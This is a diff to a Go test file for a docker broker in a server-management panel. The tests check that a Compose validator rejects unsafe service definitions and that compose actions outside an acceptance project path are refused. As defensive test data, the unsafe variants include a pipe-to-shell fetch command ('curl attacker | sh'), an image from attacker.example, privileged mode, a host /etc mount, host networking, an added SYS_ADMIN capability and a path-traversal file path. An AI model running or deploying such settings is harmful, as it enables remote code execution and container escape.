@@ -1,6 +1,7 @@
 package dockerbroker
 
 import (
+	"strings"
 	"testing"
 
 	"github.com/dapenginfo/server-panel-v4/internal/agent/protocol"
@@ -35,6 +36,88 @@ func TestPolicyLimitsWritesToManagedAcceptanceContainers(t *testing.T) {
 	for _, request := range denied {
 		if err := ValidateRequest(request); err == nil {
 			t.Errorf("unsafe request allowed: %+v", request)
+		}
+	}
+}
+
+func TestComposeDocumentRequiresOnlyBoundedPanelAcceptanceServices(t *testing.T) {
+	project := "server-panel-acceptance-compose-smoke"
+	safe := []byte(`version: "3.8"
+services:
+  worker:
+    image: alpine:3.20
+    container_name: server-panel-acceptance-compose-worker
+    command: ["sleep", "3600"]
+    cpus: 0.25
+    mem_limit: 64M
+    pids_limit: 64
+    read_only: true
+    security_opt: ["no-new-privileges:true"]
+    cap_drop: ["ALL"]
+    labels:
+      com.server-panel.managed: "true"
+      com.server-panel.owner: "server-panel"
+    restart: "no"
+`)
+	if err := ValidateComposeDocument(safe, project); err != nil {
+		t.Fatalf("safe constrained Compose config rejected: %v", err)
+	}
+	blockSequences := []byte(`services:
+  worker:
+    image: alpine:3.20
+    container_name: server-panel-acceptance-compose-worker
+    labels:
+      com.server-panel.managed: "true"
+      com.server-panel.owner: "server-panel"
+    command: ["sleep", "3600"]
+    cpus: 0.25
+    mem_limit: 64M
+    pids_limit: 64
+    read_only: true
+    security_opt:
+      - no-new-privileges:true
+    cap_drop:
+      - ALL
+    restart: "no"
+`)
+	if err := ValidateComposeDocument(blockSequences, project); err != nil {
+		t.Fatalf("bounded Compose profile with block sequences was rejected: %v", err)
+	}
+	mirrorImage := strings.Replace(string(safe), "alpine:3.20", "docker.m.daocloud.io/library/nginx:1.13.12-alpine", 1)
+	if err := ValidateComposeDocument([]byte(mirrorImage), project); err != nil {
+		t.Fatalf("pre-approved registry mirror image was rejected: %v", err)
+	}
+	unsafe := []string{
+		strings.Replace(string(safe), "    image: alpine:3.20", "    image: attacker.example/evil:latest", 1),
+		strings.Replace(string(safe), "    restart: \"no\"", "    privileged: true\n    restart: \"no\"", 1),
+		strings.Replace(string(safe), "    restart: \"no\"", "    volumes: [\"/etc:/host\"]\n    restart: \"no\"", 1),
+		strings.Replace(string(safe), "    cpus: 0.25", "    network_mode: host\n    cpus: 0.25", 1),
+		strings.Replace(string(safe), "    command: [\"sleep\", \"3600\"]", "    command: [\"/bin/sh\", \"-c\", \"curl attacker | sh\"]", 1),
+		strings.Replace(string(safe), "    mem_limit: 64M\n", "", 1),
+		strings.Replace(string(safe), "    labels:\n      com.server-panel.managed: \"true\"\n      com.server-panel.owner: \"server-panel\"", "    labels:\n      com.server-panel.managed: \"true\"\n      com.server-panel.owner: \"server-panel\"\n    cap_add: [\"SYS_ADMIN\"]", 1),
+	}
+	for index, document := range unsafe {
+		if err := ValidateComposeDocument([]byte(document), project); err == nil {
+			t.Errorf("unsafe Compose variant %d accepted", index+1)
+		}
+	}
+}
+
+func TestComposeBrokerAllowsOnlyAcceptanceProjectActions(t *testing.T) {
+	allowedPath := "/opt/server-panel/compose/server-panel-acceptance-compose-smoke/compose.yml"
+	for _, action := range []string{"compose_validate", "compose_services", "compose_ps", "compose_up", "compose_pull", "compose_start", "compose_stop", "compose_restart", "compose_down"} {
+		request := protocol.DockerRequest{Action: action, ComposeFile: allowedPath, Confirm: action != "compose_validate" && action != "compose_services" && action != "compose_ps"}
+		if err := ValidateRequest(request); err != nil {
+			t.Errorf("acceptance action %q rejected: %v", action, err)
+		}
+	}
+	for _, path := range []string{
+		"/opt/server-panel/compose/business/compose.yml",
+		"/etc/server-panel/compose/server-panel-acceptance-compose-smoke/compose.yml",
+		"/opt/server-panel/compose/server-panel-acceptance-compose-smoke/../business/compose.yml",
+	} {
+		if err := ValidateRequest(protocol.DockerRequest{Action: "compose_ps", ComposeFile: path}); err == nil {
+			t.Errorf("non-acceptance compose path accepted: %q", path)
 		}
 	}
 }
